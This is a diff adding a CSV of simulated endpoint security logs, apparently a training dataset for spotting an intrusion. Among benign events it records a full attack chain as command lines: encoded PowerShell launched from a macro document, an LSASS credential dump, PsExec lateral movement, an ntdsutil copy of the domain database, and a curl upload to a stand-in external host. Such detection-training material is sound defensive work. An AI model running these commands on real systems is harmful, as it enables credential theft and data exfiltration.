@@ -1,0 +1,51 @@
+event_id,event_timestamp,agent_hostname,agent_os_type,agent_ip,event_type,event_sub_type,actor_effective_username,actor_process_image_name,action_process_image_name,action_process_image_command_line,action_process_image_sha256,action_remote_ip,action_remote_port,dst_domain,action_file_path,bytes_sent,logon_type
+1001,2026-11-30 08:55:10,WS-FIN-01,WINDOWS,10.10.1.21,LOGIN,SUCCESS,priya.sharma,,,,,,,,,,INTERACTIVE
+1002,2026-11-30 08:56:02,WS-FIN-01,WINDOWS,10.10.1.21,PROCESS,START,priya.sharma,explorer.exe,chrome.exe,"""C:\Program Files\Google\Chrome\Application\chrome.exe""",b2c8b0b079df94016426b7efb466326bf03c368e34ebb8aa03d7fed88a5bc264,,,,,,
+1003,2026-11-30 08:56:40,WS-FIN-01,WINDOWS,10.10.1.21,NETWORK,CONNECT,priya.sharma,chrome.exe,,,,198.51.100.20,443,intranet.example.com,,5120,
+1004,2026-11-30 08:58:15,WS-FIN-01,WINDOWS,10.10.1.21,PROCESS,START,priya.sharma,explorer.exe,outlook.exe,"""C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE""",9c11fa80a2914d0816d89f9eed7d4a7c7f605c4386f84c23d5e5bbf1d869ead6,,,,,,
+1005,2026-11-30 09:02:11,WS-HR-02,WINDOWS,10.10.1.22,LOGIN,SUCCESS,rahul.verma,,,,,,,,,,INTERACTIVE
+1006,2026-11-30 09:03:00,WS-HR-02,WINDOWS,10.10.1.22,PROCESS,START,rahul.verma,explorer.exe,teams.exe,"""C:\Users\rahul.verma\AppData\Local\Microsoft\Teams\current\Teams.exe""",a85ab8663f5903dad710402d14c253aea70d239c269cdf6985fbfea03ea9bda5,,,,,,
+1007,2026-11-30 09:04:30,WS-IT-03,WINDOWS,10.10.1.23,LOGIN,SUCCESS,anita.desai,,,,,,,,,,INTERACTIVE
+1008,2026-11-30 09:05:12,WS-IT-03,WINDOWS,10.10.1.23,PROCESS,START,anita.desai,explorer.exe,mmc.exe,mmc.exe dsa.msc,f8ecf91a1f6f2e28bdd8052e765f2282f7313f09a6b30599eacba1706604a605,,,,,,
+1009,2026-11-30 09:06:00,SRV-WEB-01,LINUX,10.10.2.5,PROCESS,START,root,systemd,nginx,nginx -g daemon off;,05cdc34bccaa29d6b08e45b7fd66bf8083eb09fa8dffb4e73cdaad3fc3f62a3a,,,,,,
+1010,2026-11-30 09:10:44,WS-HR-02,WINDOWS,10.10.1.22,DNS,QUERY,rahul.verma,teams.exe,,,,,,teams.example.com,,,
+1011,2026-11-30 09:12:01,SRV-WEB-01,LINUX,10.10.2.5,LOGIN,FAILURE,admin,sshd,,,,192.0.2.15,22,,,,SSH
+1012,2026-11-30 09:12:04,SRV-WEB-01,LINUX,10.10.2.5,LOGIN,FAILURE,admin,sshd,,,,192.0.2.15,22,,,,SSH
+1013,2026-11-30 09:12:08,SRV-WEB-01,LINUX,10.10.2.5,LOGIN,FAILURE,root,sshd,,,,192.0.2.15,22,,,,SSH
+1014,2026-11-30 09:12:11,SRV-WEB-01,LINUX,10.10.2.5,LOGIN,FAILURE,root,sshd,,,,192.0.2.15,22,,,,SSH
+1015,2026-11-30 09:12:15,SRV-WEB-01,LINUX,10.10.2.5,LOGIN,FAILURE,test,sshd,,,,192.0.2.15,22,,,,SSH
+1016,2026-11-30 09:12:19,SRV-WEB-01,LINUX,10.10.2.5,LOGIN,FAILURE,oracle,sshd,,,,192.0.2.15,22,,,,SSH
+1017,2026-11-30 09:12:24,SRV-WEB-01,LINUX,10.10.2.5,LOGIN,FAILURE,ubuntu,sshd,,,,192.0.2.15,22,,,,SSH
+1018,2026-11-30 09:12:29,SRV-WEB-01,LINUX,10.10.2.5,LOGIN,FAILURE,deploy,sshd,,,,192.0.2.15,22,,,,SSH
+1019,2026-11-30 09:15:00,LNX-APP-01,LINUX,10.10.2.8,PROCESS,START,svc_backup,cron,rsync,rsync -az /data backup01:/backups,7f5090f86b5b0edc6718979487958a4f8800ecb106b5dc7f88b561064833e6ff,,,,,,
+1020,2026-11-30 09:15:02,LNX-APP-01,LINUX,10.10.2.8,NETWORK,CONNECT,svc_backup,rsync,,,,10.10.2.20,873,,,1048576,
+1021,2026-11-30 09:20:05,WS-FIN-01,WINDOWS,10.10.1.21,FILE,WRITE,priya.sharma,outlook.exe,,,,,,,C:\Users\priya.sharma\Downloads\Invoice_Nov2026.docm,,
+1022,2026-11-30 09:20:31,WS-FIN-01,WINDOWS,10.10.1.21,PROCESS,START,priya.sharma,outlook.exe,winword.exe,"""WINWORD.EXE"" /n ""C:\Users\priya.sharma\Downloads\Invoice_Nov2026.docm""",ca526e895858a58046a982156e0f5813939185a7291721cbf2bca5493e1f2369,,,,,,
+1023,2026-11-30 09:20:48,WS-FIN-01,WINDOWS,10.10.1.21,PROCESS,START,priya.sharma,winword.exe,powershell.exe,powershell.exe -nop -w hidden -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcATABlAGEAcgBuAHcAaQB0AGgAUABHACAAbABhAGIAIABwAGEAeQBsAG8AYQBkACcA,2d6be3a8aafc0516af39c53f64e6c1ea4dfa74174b7a192ba794eff15668a6f2,,,,,,
+1024,2026-11-30 09:20:50,WS-FIN-01,WINDOWS,10.10.1.21,DNS,QUERY,priya.sharma,powershell.exe,,,,,,cdn-update.example.net,,,
+1025,2026-11-30 09:20:51,WS-FIN-01,WINDOWS,10.10.1.21,NETWORK,CONNECT,priya.sharma,powershell.exe,,,,203.0.113.50,443,cdn-update.example.net,,48211,
+1026,2026-11-30 09:21:30,WS-FIN-01,WINDOWS,10.10.1.21,FILE,WRITE,priya.sharma,powershell.exe,,,,,,,C:\Users\Public\svchost32.exe,,
+1027,2026-11-30 09:21:45,WS-FIN-01,WINDOWS,10.10.1.21,PROCESS,START,priya.sharma,powershell.exe,svchost32.exe,C:\Users\Public\svchost32.exe,25f7352da6c696d988df3b1f77e23f35b9937fe0f870743212d2304d3cb2c5e9,,,,,,
+1028,2026-11-30 09:22:10,WS-FIN-01,WINDOWS,10.10.1.21,NETWORK,CONNECT,priya.sharma,svchost32.exe,,,,203.0.113.50,8443,,,2048,
+1029,2026-11-30 09:25:00,WS-FIN-01,WINDOWS,10.10.1.21,PROCESS,START,priya.sharma,svchost32.exe,rundll32.exe,"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Users\Public\lsass.dmp full",df1b02c03ec09ff5edfb04d5dd0e51e3c4e328321d398541c63984b7303db55d,,,,,,
+1030,2026-11-30 09:25:05,WS-FIN-01,WINDOWS,10.10.1.21,FILE,WRITE,priya.sharma,rundll32.exe,,,,,,,C:\Users\Public\lsass.dmp,,
+1031,2026-11-30 09:30:00,WS-HR-02,WINDOWS,10.10.1.22,PROCESS,START,rahul.verma,teams.exe,msedge.exe,"""msedge.exe"" --single-argument https://hr.example.com",e0d9a234865eed7785ff1d929f75755bf117b917b0e1f1150251afe7631df914,,,,,,
+1032,2026-11-30 09:31:12,WS-FIN-01,WINDOWS,10.10.1.21,PROCESS,START,priya.sharma,svchost32.exe,psexec.exe,psexec.exe \\SRV-DC-01 -u LEARNWITHPG\anita.desai cmd.exe,5537aa33c9ef509a73c885a68fc3cbcabe12e91790b09288a98bece222b55a64,,,,,,
+1033,2026-11-30 09:31:13,WS-FIN-01,WINDOWS,10.10.1.21,NETWORK,CONNECT,priya.sharma,psexec.exe,,,,10.10.0.10,445,,,8192,
+1034,2026-11-30 09:31:15,SRV-DC-01,WINDOWS,10.10.0.10,LOGIN,SUCCESS,anita.desai,,,,,10.10.1.21,,,,,NETWORK
+1035,2026-11-30 09:31:20,SRV-DC-01,WINDOWS,10.10.0.10,PROCESS,START,anita.desai,services.exe,psexesvc.exe,C:\Windows\PSEXESVC.exe,d71e06c91d37674ae1d1a9d1ffaede042cea14a53cd5f13e4187373ce72253fd,,,,,,
+1036,2026-11-30 09:31:25,SRV-DC-01,WINDOWS,10.10.0.10,PROCESS,START,anita.desai,psexesvc.exe,cmd.exe,cmd.exe,3fa3f3ab92d4e09cef53b1bb11da6e5457a1e7a6fab7f2e7e597f47c1a7be205,,,,,,
+1037,2026-11-30 09:33:02,SRV-DC-01,WINDOWS,10.10.0.10,PROCESS,START,anita.desai,cmd.exe,ntdsutil.exe,"ntdsutil.exe ""ac i ntds"" ""ifm"" ""create full C:\Temp\ntds"" q q",1d9d0a2e73a4c71461d494f68c32316f9f527684986d078a744cfcce8ec7e8a4,,,,,,
+1038,2026-11-30 09:35:10,WS-IT-03,WINDOWS,10.10.1.23,PROCESS,START,anita.desai,mmc.exe,powershell.exe,powershell.exe Get-ADUser -Filter * -Properties LastLogonDate,2d6be3a8aafc0516af39c53f64e6c1ea4dfa74174b7a192ba794eff15668a6f2,,,,,,
+1039,2026-11-30 09:36:00,WS-HR-02,WINDOWS,10.10.1.22,LOGIN,FAILURE,rahul.verma,,,,,,,,,,INTERACTIVE
+1040,2026-11-30 09:36:20,WS-HR-02,WINDOWS,10.10.1.22,LOGIN,SUCCESS,rahul.verma,,,,,,,,,,INTERACTIVE
+1041,2026-11-30 09:40:10,SRV-DC-01,WINDOWS,10.10.0.10,PROCESS,START,anita.desai,cmd.exe,tar.exe,tar.exe -cf C:\Temp\ntds.tar C:\Temp\ntds,2628831cc7bd173ffd955f50de062f08271a0ed4cabfaef5fc12832a37de7216,,,,,,
+1042,2026-11-30 09:42:30,SRV-DC-01,WINDOWS,10.10.0.10,PROCESS,START,anita.desai,cmd.exe,curl.exe,curl.exe -T C:\Temp\ntds.tar https://files-share.example.org/upload,301456f72b7d8cef804ec9fc3472b40bce15f34a5f72fa9f8affccf49e5e2c6a,,,,,,
+1043,2026-11-30 09:42:31,SRV-DC-01,WINDOWS,10.10.0.10,DNS,QUERY,anita.desai,curl.exe,,,,,,files-share.example.org,,,
+1044,2026-11-30 09:42:32,SRV-DC-01,WINDOWS,10.10.0.10,NETWORK,CONNECT,anita.desai,curl.exe,,,,198.51.100.77,443,files-share.example.org,,73400320,
+1045,2026-11-30 09:45:00,WS-FIN-01,WINDOWS,10.10.1.21,PROCESS,START,priya.sharma,explorer.exe,excel.exe,"""C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE""",36e2c4008d71d8e2a404a81518389727662fa8e6aa16bec9aa23f7ea03877f5e,,,,,,
+1046,2026-11-30 09:50:00,SRV-WEB-01,LINUX,10.10.2.5,NETWORK,CONNECT,root,nginx,,,,198.51.100.30,443,,,20480,
+1047,2026-11-30 10:00:00,WS-IT-03,WINDOWS,10.10.1.23,PROCESS,START,anita.desai,explorer.exe,chrome.exe,"""C:\Program Files\Google\Chrome\Application\chrome.exe""",b2c8b0b079df94016426b7efb466326bf03c368e34ebb8aa03d7fed88a5bc264,,,,,,
+1048,2026-11-30 10:02:00,SRV-DC-01,WINDOWS,10.10.0.10,PROCESS,START,NT AUTHORITY\SYSTEM,services.exe,svchost.exe,C:\Windows\system32\svchost.exe -k netsvcs,c6aac8097ac363eae441bca71ddaa30b4d9c15e1175d104d254650146c730c90,,,,,,
+1049,2026-11-30 10:05:00,LNX-APP-01,LINUX,10.10.2.8,LOGIN,SUCCESS,svc_backup,,,,,10.10.2.20,22,,,,SSH
+1050,2026-11-30 10:10:00,WS-HR-02,WINDOWS,10.10.1.22,DNS,QUERY,rahul.verma,msedge.exe,,,,,,hr.example.com,,,
